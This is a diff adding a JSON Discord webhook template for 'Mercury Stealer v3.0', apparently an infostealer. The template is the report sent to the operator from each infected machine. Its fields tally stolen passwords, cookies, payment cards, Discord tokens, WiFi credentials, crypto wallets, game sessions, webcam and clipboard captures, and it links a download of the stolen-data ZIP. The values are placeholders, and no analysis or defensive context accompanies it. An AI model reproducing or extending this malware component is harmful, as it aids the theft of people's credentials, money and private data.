@@ -1,0 +1,38 @@
+{
+  "username": "Mercury Stealer v3.0",
+  "embeds": [
+    {
+      "title": "***Mercury Stealer***",
+      "description": "***Mercury Stealer Full Info***",
+      "url": "https://github.com/mercury/stealer",
+      "color": 0,
+      "thumbnail": {
+        "url": "https://i.ibb.co/LhbZQN99/e42ad5c315c94e71454d922d961277d3.jpg"
+      },
+      "fields": [
+        { "name": "Hostname", "value": "``DESKTOP-XXXXXXX``", "inline": true },
+        { "name": "Username", "value": "``user``", "inline": true },
+        { "name": "Screenshot", "value": "``Yes``", "inline": true },
+        { "name": "Passwords", "value": "``0``", "inline": true },
+        { "name": "Cookies", "value": "``0``", "inline": true },
+        { "name": "Cards", "value": "``0``", "inline": true },
+        { "name": "Addresses", "value": "``0``", "inline": true },
+        { "name": "History", "value": "``0``", "inline": true },
+        { "name": "Discord Tokens", "value": "``0``", "inline": true },
+        { "name": "WiFi", "value": "``0``", "inline": true },
+        { "name": "Wallets", "value": "``0``", "inline": true },
+        { "name": "Games", "value": "``0``", "inline": true },
+        { "name": "Sessions", "value": "``0``", "inline": true },
+        { "name": "Clipboard", "value": "``No``", "inline": true },
+        { "name": "Growtopia", "value": "``No``", "inline": true },
+        { "name": "Webcam", "value": "``No``", "inline": true },
+        { "name": "Sysinfo", "value": "``Yes``", "inline": true },
+        { "name": "Files", "value": "``0``", "inline": true },
+        { "name": "Download", "value": "[Download ZIP](https://store1.gofile.io/download/...)", "inline": false }
+      ],
+      "footer": {
+        "text": "Mercury Stealer v3.0 | https://github.com/mercury/stealer"
+      }
+    }
+  ]
+}
